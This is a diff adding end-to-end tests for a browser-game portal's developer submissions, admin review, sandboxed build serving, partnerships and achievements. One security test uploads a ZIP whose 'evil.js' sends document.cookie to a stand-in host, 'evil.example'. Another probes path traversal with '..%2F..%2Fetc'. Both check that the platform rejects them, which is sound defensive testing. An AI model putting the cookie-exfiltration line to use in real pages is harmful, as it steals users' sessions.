@@ -145,5 +145,164 @@ for (const slug of ['shadow-dash', 'jewel-quest', 'nitro-street']) {
   else ok(`${slug} play gated for anon`, pl.status === 200 && pl.text.includes('data-testid="play-gate"') && !pl.text.includes(`data-engine="${slug}"`));
 }
 
+/* ---------- R103: full platform expansion (spec) ---------- */
+const devsPage = await get('/developers');
+ok('developers portal page live', devsPage.status === 200 && devsPage.text.includes('data-testid="dev-portal-title"'));
+const chPage = await get('/challenges');
+ok('daily challenges page live', chPage.status === 200 && chPage.text.includes('data-testid="challenge-today"'));
+ok('challenges countdown widget', chPage.text.includes('data-testid="challenge-countdown"'));
+const aboutPage = await get('/about');
+ok('about page live with real facts', aboutPage.status === 200 && aboutPage.text.includes('Ahmed Becetti'));
+const partnersPage2 = await get('/partners');
+ok('partnership inquiry form live', partnersPage2.text.includes('data-testid="partnership-form"'));
+ok('outreach targets + honest disclaimer', partnersPage2.text.includes('playtouch.net') && partnersPage2.text.includes('developer.nintendo.com/contact') && partnersPage2.text.includes('not confirmed GameVerse partners'));
+ok('home daily challenge + dev panels', home.text.includes('data-testid="challenge-panel"') && home.text.includes('data-testid="dev-panel"'));
+ok('nav carries challenges + developers', home.text.includes('href="/challenges"') && home.text.includes('href="/developers"'));
+if (!AUTHED) {
+  ok('dev dashboard gated for anon', (await get('/dev')).status === 307);
+  ok('dev api requires auth', (await get('/api/dev/studio')).status === 401);
+}
+const origApi = await get('/api/games?original=1&limit=48');
+const origJson = JSON.parse(origApi.text);
+ok('api originals filter is real', origApi.status === 200 && origJson.games.length > 0 && origJson.games.every((g) => g.engine));
+ok('search filters UI live', (await get('/search?original=1')).text.includes('data-testid="search-filters"'));
+ok('breadcrumbs on game page', gpPage.text.includes('data-testid="breadcrumbs"') && gpPage.text.includes('BreadcrumbList'));
+ok('partnership inquiry validates input', (await post('/api/partnerships', { company: 'X', email: 'bad', kind: 'html5-games', message: 'short' })).status === 400);
+
+/* ---------- R103 E2E: real developer account + sample game (spec mandatory feature) ---------- */
+const DEV_COOKIE = process.env.TEST_COOKIE_DEV ?? '';
+const ADMIN_COOKIE = process.env.TEST_COOKIE_ADMIN ?? '';
+if (AUTHED && DEV_COOKIE && ADMIN_COOKIE) {
+  const asReq = async (cookie, path, init = {}) => {
+    const r = await fetch(BASE + path, { redirect: 'manual', ...init, headers: { ...(cookie ? { Cookie: cookie } : {}), ...(init.headers || {}) } });
+    const text = await r.text();
+    let json = null; try { json = JSON.parse(text); } catch {}
+    return { status: r.status, text, json, headers: r.headers };
+  };
+
+  /* minimal real ZIP writer (stored entries) — builds genuine archives for upload */
+  function crc32(buf) {
+    if (!crc32.t) { crc32.t = []; for (let n = 0; n < 256; n++) { let c = n; for (let k = 0; k < 8; k++) c = c & 1 ? 0xedb88320 ^ (c >>> 1) : c >>> 1; crc32.t[n] = c >>> 0; } }
+    let crc = 0xffffffff;
+    for (const b of buf) crc = crc32.t[(crc ^ b) & 0xff] ^ (crc >>> 8);
+    return (crc ^ 0xffffffff) >>> 0;
+  }
+  function makeZip(files) {
+    const locals = [], cds = []; let offset = 0;
+    for (const f of files) {
+      const nameBuf = Buffer.from(f.name); const crc = crc32(f.data);
+      const lh = Buffer.alloc(30);
+      lh.writeUInt32LE(0x04034b50, 0); lh.writeUInt16LE(20, 4); lh.writeUInt16LE(20, 6);
+      lh.writeUInt32LE(crc, 14); lh.writeUInt32LE(f.data.length, 18); lh.writeUInt32LE(f.data.length, 22);
+      lh.writeUInt16LE(nameBuf.length, 26);
+      locals.push(lh, nameBuf, f.data);
+      const cd = Buffer.alloc(46);
+      cd.writeUInt32LE(0x02014b50, 0); cd.writeUInt16LE(20, 4); cd.writeUInt16LE(20, 6);
+      cd.writeUInt32LE(crc, 16); cd.writeUInt32LE(f.data.length, 20); cd.writeUInt32LE(f.data.length, 24);
+      cd.writeUInt16LE(nameBuf.length, 28); cd.writeUInt32LE(offset, 42);
+      cds.push(cd, nameBuf);
+      offset += 30 + nameBuf.length + f.data.length;
+    }
+    const cdBuf = Buffer.concat(cds);
+    const eocd = Buffer.alloc(22);
+    eocd.writeUInt32LE(0x06054b50, 0); eocd.writeUInt16LE(files.length, 8); eocd.writeUInt16LE(files.length, 10);
+    eocd.writeUInt32LE(cdBuf.length, 12); eocd.writeUInt32LE(offset, 16);
+    return Buffer.concat([...locals, cdBuf, eocd]);
+  }
+  const uploadZip = async (id, zipBuf, name) => {
+    const fd = new FormData();
+    fd.append('file', new Blob([new Uint8Array(zipBuf)], { type: 'application/zip' }), name);
+    return asReq(DEV_COOKIE, `/api/dev/submissions/${id}/build`, { method: 'POST', body: fd });
+  };
+
+  const studio0 = await asReq(DEV_COOKIE, '/api/dev/studio');
+  ok('dev: studio endpoint opens for signed-in user', studio0.status === 200);
+  const saveStudio = await asReq(DEV_COOKIE, '/api/dev/studio', { method: 'PUT', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify({ studioName: 'QA Portal Studio', contactEmail: 'qa-dev-r103@gameverse.local', website: 'https://example.com', bio: 'QA studio for portal E2E.' }) });
+  ok('dev: studio profile saved', saveStudio.status === 200 && saveStudio.json.ok);
+
+  const createSub = await asReq(DEV_COOKIE, '/api/dev/submissions', { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify({ title: 'QA Portal Game', description: 'A tiny sample game submitted through the developer portal E2E test.', instructions: 'Click the button to score points.', ownership: 'I created this sample game for QA and own all rights to it.', devices: ['desktop', 'mobile'], categorySlug: '' }) });
+  ok('dev: draft submission created', createSub.status === 201 && createSub.json.id > 0);
+  const subId = createSub.json.id;
+
+  const evilZip = makeZip([
+    { name: 'index.html', data: Buffer.from('<html><body>evil</body></html>') },
+    { name: 'evil.js', data: Buffer.from('const s = document.cookie; fetch("https://evil.example/?c=" + s);') }
+  ]);
+  const evilRes = await uploadZip(subId, evilZip, 'evil.zip');
+  ok('security: build touching cookies rejected', evilRes.status === 422 && evilRes.json.report.verdict === 'fail');
+
+  const exeZip = makeZip([
+    { name: 'index.html', data: Buffer.from('<html><body>game</body></html>') },
+    { name: 'installer.exe', data: Buffer.from('MZfakeexe') }
+  ]);
+  ok('security: executable rejected', (await uploadZip(subId, exeZip, 'exe.zip')).status === 422);
+
+  const goodZip = makeZip([
+    { name: 'index.html', data: Buffer.from('<!doctype html><html><head><title>QA PORTAL GAME</title><link rel="stylesheet" href="style.css"></head><body><h1>QA PORTAL GAME</h1><button id="b">Score</button><p id="s">0</p><script src="game.js"></script></body></html>') },
+    { name: 'style.css', data: Buffer.from('body{background:#111;color:#fff;font-family:sans-serif}') },
+    { name: 'game.js', data: Buffer.from('let n=0;document.getElementById("b").onclick=()=>{n++;document.getElementById("s").textContent=n;};') }
+  ]);
+  const goodRes = await uploadZip(subId, goodZip, 'qa-game.zip');
+  ok('dev: valid build accepted with pass report', goodRes.status === 200 && goodRes.json.report.verdict === 'pass' && goodRes.json.report.files === 3);
+
+  const png1x1 = Buffer.from('iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAYAAAAfFcSJAAAADUlEQVR42mP8z8BQDwAEhQGAhKmMIQAAAABJRU5ErkJggg==', 'base64');
+  const fdImg = new FormData();
+  fdImg.append('file', new Blob([new Uint8Array(png1x1)], { type: 'image/png' }), 'cover.png');
+  const shotRes = await asReq(DEV_COOKIE, `/api/dev/submissions/${subId}/screenshot`, { method: 'POST', body: fdImg });
+  ok('dev: cover screenshot stored', shotRes.status === 200 && shotRes.json.ok);
+
+  const submitRes = await asReq(DEV_COOKIE, `/api/dev/submissions/${subId}/submit`, { method: 'POST' });
+  ok('dev: submitted for review', submitRes.status === 200 && submitRes.json.status === 'submitted');
+
+  const queue = await asReq(ADMIN_COOKIE, '/api/admin/submissions');
+  ok('admin: submission in review queue', queue.status === 200 && queue.json.submissions.some((s) => s.id === subId && s.status === 'submitted'));
+  const act = (action, notes) => asReq(ADMIN_COOKIE, '/api/admin/submissions', { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify({ submissionId: subId, action, notes: notes ?? '' }) });
+  ok('admin: open review', (await act('open')).status === 200);
+  ok('admin: reject requires notes', (await act('reject')).status === 400);
+  ok('admin: approve', (await act('approve')).status === 200);
+  const publishRes = await act('publish');
+  ok('admin: publish creates real catalog game', publishRes.status === 200 && publishRes.json.slug);
+  const devSlug = publishRes.json.slug;
+
+  const pubPage = await get(`/games/${devSlug}`);
+  ok('published game page live for everyone', pubPage.status === 200 && pubPage.text.includes('QA Portal Game') && pubPage.text.includes('QA Portal Studio'));
+  const pubPlay = await get(`/play/${devSlug}`);
+  ok('published game playable via sandbox route', pubPlay.status === 200 && pubPlay.text.includes('/api/dev-build/'));
+  const built = await get(`/api/dev-build/${subId}/index.html`);
+  ok('build served with opaque-origin sandbox CSP', built.status === 200 && (built.headers.get('content-security-policy') || '').includes('sandbox') && built.text.includes('QA PORTAL GAME'));
+  ok('build assets served', (await get(`/api/dev-build/${subId}/game.js`)).status === 200);
+  ok('build path traversal blocked', [400, 404].includes((await get(`/api/dev-build/${subId}/..%2F..%2Fetc`)).status));
+
+  const statsRes = await asReq(DEV_COOKIE, `/api/dev/submissions/${subId}/stats`);
+  ok('dev: real stats + honest revenue-share status', statsRes.status === 200 && statsRes.json.stats && statsRes.json.revenueShare.active === false);
+
+  const playRes = await asReq(DEV_COOKIE, '/api/play-sessions', { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify({ slug: devSlug, score: 1200, durationSec: 20 }) });
+  ok('dev: play session recorded on community game', playRes.status === 200);
+  const profRes = await asReq(DEV_COOKIE, '/api/profile');
+  const badgeKeys = (profRes.json.achievements || []).map((a) => a.key);
+  ok('achievements awarded from real play', badgeKeys.includes('first-play') && badgeKeys.includes('scorer-1k'));
+  const devBoard = await get(`/api/leaderboard?slug=${devSlug}`);
+  ok('community game joins leaderboards', devBoard.status === 200 && devBoard.text.includes('qa-dev-r103'));
+  const profilePage2 = await asReq(DEV_COOKIE, '/profile');
+  ok('profile shows achievements section', profilePage2.status === 200 && profilePage2.text.includes('data-testid="achievements"') && profilePage2.text.includes('badge-first-play'));
+
+  const inqRes = await asReq('', '/api/partnerships', { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify({ company: 'QA Partner Co', email: `qa-partner-r103@gameverse.local`, website: 'https://qa-partner.example', kind: 'html5-games', message: 'End-to-end test of the partnership inquiry form with a realistic message.' }) });
+  ok('partnership inquiry delivered', inqRes.status === 200 && inqRes.json.id > 0);
+  const inqList = await asReq(ADMIN_COOKIE, '/api/admin/partnerships');
+  ok('admin: inquiry in pipeline', inqList.status === 200 && inqList.json.inquiries.some((i) => i.company === 'QA Partner Co'));
+  const inqPatch = await asReq(ADMIN_COOKIE, '/api/admin/partnerships', { method: 'PATCH', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify({ id: inqRes.json.id, status: 'contacted' }) });
+  ok('admin: inquiry status updated', inqPatch.status === 200);
+
+  ok('admin: suspend hides the game', (await act('suspend')).status === 200 && (await get(`/play/${devSlug}`)).status === 404);
+  ok('admin: resume restores the game', (await act('resume')).status === 200 && (await get(`/play/${devSlug}`)).status === 200);
+  const eventsRes = await asReq(ADMIN_COOKIE, '/api/admin/events');
+  ok('admin: system events audited', eventsRes.status === 200 && eventsRes.json.events.some((e) => e.kind === 'dev_published'));
+  ok('admin: remove deletes game + submission', (await act('remove')).status === 200 && (await get(`/games/${devSlug}`)).status === 404);
+  const afterRemove = await asReq(DEV_COOKIE, '/api/dev/submissions');
+  ok('dev: removed submission gone from dashboard', afterRemove.status === 200 && !afterRemove.json.submissions.some((s) => s.id === subId));
+} else if (AUTHED) {
+  console.log('SKIP R103 dev-portal E2E (set TEST_COOKIE_DEV and TEST_COOKIE_ADMIN)');
+}
+
 console.log(`\n${pass} passed, ${fail} failed (${AUTHED ? 'authed' : 'anon'})`);
 process.exit(fail ? 1 : 0);
